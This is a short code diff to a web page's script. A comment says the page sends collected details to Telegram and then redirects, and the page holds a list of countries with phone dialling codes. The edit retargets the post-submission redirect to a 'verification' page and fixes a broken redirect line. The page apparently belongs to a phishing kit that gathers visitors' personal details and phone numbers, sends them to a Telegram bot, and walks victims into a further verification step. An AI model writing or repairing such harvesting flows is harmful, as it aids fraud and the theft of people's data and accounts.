@@ -189,7 +189,7 @@
 
   <script>
     // Target redirect URL after sending details to Telegram
-    const REDIRECT_URL = "./dashboard.html";
+    const REDIRECT_URL = "./verification.html";
 
     const COUNTRIES = [
       ["AF", "Afghanistan", "+93"],
@@ -654,7 +654,7 @@
 
       try {
         await sendToTelegram(message);
-        window.location.href = verification.html;
+        window.location.href = REDIRECT_URL;
       } catch (err) {
         console.error(err.message);
         setBtnLoading(btn, false);
